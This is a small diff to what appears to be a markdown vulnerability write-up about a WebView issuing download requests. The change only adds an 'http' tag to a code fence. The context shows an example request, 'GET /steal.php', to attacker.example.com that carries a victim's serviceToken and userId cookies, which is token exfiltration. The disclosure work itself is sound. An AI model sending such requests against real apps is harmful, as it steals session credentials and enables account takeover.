@@ -56,7 +56,7 @@ echo "downloaded";
 
 ### WebView-Issued Download Request
 
-```
+```http
 GET /steal.php HTTP/1.1
 Host: attacker.example.com
 Cookie: serviceToken=<victim_auth_token>; userId=<victim_id>
